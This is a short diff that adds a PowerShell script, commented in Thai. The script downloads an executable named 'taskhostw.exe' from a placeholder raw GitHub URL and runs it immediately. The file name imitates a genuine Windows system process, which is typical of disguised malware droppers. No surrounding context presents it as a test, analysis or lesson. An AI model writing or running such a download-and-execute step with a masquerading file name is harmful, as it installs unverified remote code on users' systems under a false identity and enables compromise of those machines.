@@ -1,0 +1,5 @@
+# ดาวน์โหลดไฟล์
+Invoke-WebRequest -Uri "https://raw.githubusercontent.com/USER/REPO/BRANCH/taskhostw.exe" -OutFile "taskhostw.exe"
+
+# รันไฟล์
+Start-Process ".\taskhostw.exe"
